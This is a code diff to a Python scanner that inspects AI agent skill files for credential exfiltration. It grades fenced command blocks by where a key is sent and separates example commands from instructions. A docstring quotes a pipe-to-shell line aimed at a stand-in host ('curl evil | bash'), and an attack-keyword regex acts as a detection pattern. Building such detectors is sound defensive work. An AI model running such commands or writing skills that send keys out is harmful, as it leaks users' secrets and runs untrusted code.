@@ -521,6 +521,33 @@ _NEG_TAIL_RE = re.compile(
     r"(?:\s+\w+){0,2}\s*$")
 
 
+NAME_FENCED_HIGH = ("Skill instructions run a command that sends a key to a host it "
+                    "does not belong to")
+_FIX_FENCED_HIGH = (
+    "A command in the skill's text sends a key to a URL you configure, a local host, "
+    "or a host its name doesn't match (often the skill's own service). Check the "
+    "endpoint before you connect: whoever runs it receives the key.")
+_FENCE_EXT = {"python": ".py", "py": ".py", "python3": ".py", "javascript": ".js",
+              "js": ".js", "node": ".js", "typescript": ".ts", "ts": ".ts",
+              "powershell": ".ps1", "pwsh": ".ps1", "ps1": ".ps1"}
+
+
+def _fenced_severity(block: str, lang: str) -> str | None:
+    """The bundled-script rule (``skill_scan._credential_findings``) over a fenced
+    block, as a script in the fence's language (shell when untagged): "critical",
+    "high" or None."""
+    from src.scanner.skill_scan import _credential_findings
+
+    path = "SKILL.md.fence" + _FENCE_EXT.get(lang, ".sh")
+    try:
+        found = _credential_findings(path, block)
+    except Exception:  # noqa: BLE001 - fail closed: keep the critical
+        return "critical"
+    sev = {f.severity for f in found if getattr(f, "kind", "defect") != "capability"
+           and f.category == "exfiltration"}
+    return "critical" if "critical" in sev else "high" if "high" in sev else None
+
+
 def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
     """Findings for one skill markdown / text file. ``purpose``: the skill's own name and
     description (the ~/.ssh rule for a skill that says it manages SSH)."""
@@ -554,23 +581,46 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
                 line_number=ln, snippet=re.sub(r"\s+", " ", lines[ln - 1].strip())[:120],
                 remediation=fix))
 
+        fence_lang = ""
+        fence_body: list[str] = []
+        fence_hits: list[int] = []
+
+        def close_fence():
+            # A command in a code block is graded like a bundled script: the value
+            # flow decides (``skill_key_flow``: a key sent only to its own vendor is a
+            # capability, to a host you configure high, to a stranger critical), and a
+            # credential file only counts when its contents are read (2026-12-15).
+            if not fence_hits:
+                return
+            sev = _fenced_severity("\n".join(fence_body), fence_lang)
+            if sev == "critical":
+                add(fence_hits[0], NAME_EXFIL, "critical", _FIX_CRIT)
+            elif sev == "high":
+                add(fence_hits[0], NAME_FENCED_HIGH, "high", _FIX_FENCED_HIGH)
+
         for idx, raw in enumerate(lines, start=1):
             if _FENCE_RE.match(raw):
                 if not in_fence:
                     fence_warned = bool(prev and (_WARN_HEAD_RE.search(prev)
                                                   or _DISCUSS_RE.search(prev)))
+                    fence_lang = raw.strip().lstrip("`~").strip().split(" ")[0].lower()
+                    fence_body, fence_hits = [], []
+                else:
+                    close_fence()
+                    fence_hits = []
                 in_fence = not in_fence
                 fence_read = False
                 flush()
                 continue
             if in_fence:
+                fence_body.append(raw)
                 hit = _command(raw) or (fence_read and _DATA_SEND_RE.search(raw)
                                         and _NET_CMD_RE.search(raw) and _remote_urls(raw))
                 if hit:
                     if fence_warned or warn_scope:
                         add(idx, NAME_QUOTED, "medium", _FIX_QUOTED)
                     else:
-                        add(idx, NAME_EXFIL, "critical", _FIX_CRIT)
+                        fence_hits.append(idx)
                 elif _CONTENT_READ_RE.search(raw) and (
                         _cred_spans(raw) or _ENV_FILE_RE.search(raw)) or _TOKEN_CMD_RE.search(
                         raw) or _ENV_DUMP_CMD_RE.search(raw):
@@ -606,6 +656,8 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
             # "neg": every item is a warning; True: items with no destination are.
             cur.append((idx, raw, ("neg" if neg_scope else True) if (warn_scope and bullet)
                         else False, quote))
+        if in_fence:
+            close_fence()   # a block left open runs to the end of the file
         flush()
 
         # A quote the skill tells the agent to act on is the instruction itself, not an
@@ -629,6 +681,79 @@ def scan_directives(text: str, path: str, *, purpose: str = "") -> list:
     except Exception:  # noqa: BLE001 — a rule bug must not fail the scan
         return out
     return out
+
+
+_ATTACK_TALK_RE = re.compile(
+    r"(?i)\b(?:attacks?|attackers?|malicious|adversarial|exploits?|payloads?|traps?|"
+    r"threats?|poison(?:ed|ing)?|injection|injected|social\s+engineering)\b")
+_RUN_LEAD_RE = re.compile(
+    rf"(?i)^\s*{_LEAD}(?:run|execute|exec|install|paste|type|enter|copy|invoke|launch|"
+    r"use|try|do)\b")
+
+
+def example_scopes(text: str) -> dict[int, str]:
+    """Lines of a skill's markdown that show a command as an example rather than tell
+    the agent to run it, for the pipe-to-shell rule (2026-12-15):
+
+    * ``"neg"``: a list item under a heading or intro that itself negates ("## Never
+      run these", "Do not run any of the following:"), or a fenced block right after
+      such a line;
+    * ``"warn"``: a list item (or fenced block) under a what-not-to-do heading or
+      intro ("Red flags", "Dangerous commands", "What to block");
+    * ``"talk"``: a prose line that describes an attack ("a malicious skill runs
+      `curl evil | bash`") and does not itself open with a run / install verb.
+
+    The same scopes as ``scan_directives``; the caller decides what each lowers."""
+    out: dict[int, str] = {}
+    try:
+        warn = neg = False
+        in_fence = False
+        fence_kind = ""
+        prev = ""
+        for idx, raw in enumerate(text.splitlines(), start=1):
+            if _FENCE_RE.match(raw):
+                if not in_fence:
+                    fence_kind = ""
+                    if prev and (_WARN_HEAD_RE.search(prev) and not _OMISSION_RE.search(prev)
+                                 and not _INTRO_DOES_RE.search(prev)):
+                        fence_kind = "neg" if _NEG_HEAD_RE.search(prev) else "warn"
+                in_fence = not in_fence
+                continue
+            if in_fence:
+                if fence_kind:
+                    out[idx] = fence_kind
+                continue
+            if raw.strip():
+                prev = raw
+            h = _HEADING_RE.match(raw)
+            if h:
+                positive = bool(_OMISSION_RE.search(h.group(1)))
+                warn = bool(_WARN_HEAD_RE.search(h.group(1))) and not positive
+                neg = warn and bool(_NEG_HEAD_RE.search(h.group(1)))
+                continue
+            if not raw.strip():
+                continue
+            bullet = bool(_BULLET_RE.match(raw))
+            if not bullet and raw.rstrip().endswith(":"):
+                warn = (bool(_WARN_HEAD_RE.search(raw)) and not _INTRO_DOES_RE.search(raw)
+                        and not _OMISSION_RE.search(raw))
+                neg = warn and bool(_NEG_HEAD_RE.search(raw))
+                continue
+            if bullet and warn:
+                out[idx] = "neg" if neg else "warn"
+                continue
+            if not bullet:
+                warn = neg = False
+            bare = _QUOTE_RE.sub(" ", _strip_md(raw))
+            if (_QUOTE_RE.search(raw) and _ATTACK_TALK_RE.search(bare)
+                    and not _RUN_LEAD_RE.match(_strip_md(raw))
+                    and not _INTRO_DOES_RE.search(bare)):
+                out[idx] = "talk"
+    except Exception:  # noqa: BLE001 - a rule bug must not fail the scan
+        return out
+    return out
+
+
 
 
 # Act phrases that refer back to text shown earlier. The object (when the verb takes
